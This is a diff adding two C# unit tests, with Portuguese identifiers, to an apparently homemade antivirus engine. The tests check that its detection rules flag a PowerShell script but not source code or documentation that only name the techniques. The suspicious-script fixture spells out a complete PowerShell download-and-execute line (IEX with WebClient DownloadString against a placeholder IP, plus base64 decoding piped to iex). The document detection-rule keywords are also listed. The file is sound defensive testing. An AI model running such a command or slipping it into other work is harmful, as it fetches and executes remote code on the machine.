@@ -377,6 +377,29 @@ public sealed class MotorProprioTests : IDisposable
     }
 
     [Fact]
+    public async Task Codigo_fonte_e_documento_que_citam_tecnicas_nao_sao_suspeitos()
+    {
+        // 0.1.18: o código do próprio antivírus (.cs, .py, .md) citava "iex", "DownloadString" e "FromBase64String" e virou "Parece suspeito".
+        const string texto = "if (c.Contains(\"downloadstring\") || c.Contains(\"iex\")) { /* frombase64string + iex */ }\r\n";
+        var fonte = Arquivo("Programas.cs", Encoding.UTF8.GetBytes(texto));
+        var doc = Arquivo("V-antivirus-proprio.md", Encoding.UTF8.GetBytes("Exemplo: IEX (New-Object Net.WebClient).DownloadString(...) e [Convert]::FromBase64String\r\n"));
+        var script = Arquivo("baixa.ps1", Encoding.UTF8.GetBytes("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a'); [Convert]::FromBase64String($x) | iex\r\n"));
+        var motor = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.Falha), null, new OpcoesMotorProprio { Paralelismo = 1 });
+        var r = (await motor.VarrerAsync([fonte, doc, script], null, CancellationToken.None)).Itens.ToDictionary(i => Path.GetFileName(i.Caminho));
+        Assert.Equal(EstadoItem.SemDeteccaoLocal, r["Programas.cs"].Estado);
+        Assert.Equal(EstadoItem.SemDeteccaoLocal, r["V-antivirus-proprio.md"].Estado);
+        Assert.Equal(EstadoItem.Suspeito, r["baixa.ps1"].Estado);
+    }
+
+    [Fact]
+    public void Falha_na_assinatura_nao_vira_arquivo_nao_lido()
+    {
+        var dll = Arquivo("SketchUpAPI.dll", CriarPe(".data", false, false, 0x1000, "GetTickCount", "Sleep"));
+        var motor = new MotorProprio(PacoteRegras.Embutido(), null, new AssinaturaFixa(EstadoAssinatura.Falha), null);
+        Assert.Equal(EstadoItem.SemDeteccaoLocal, motor.Analisar(dll, CancellationToken.None).Estado);
+    }
+
+    [Fact]
     public async Task Motor_classifica_benigno_hash_listado_suspeito_e_conflito()
     {
         var benigno = Arquivo("leia-me.txt", Encoding.UTF8.GetBytes("Só um texto comum.\r\n"));
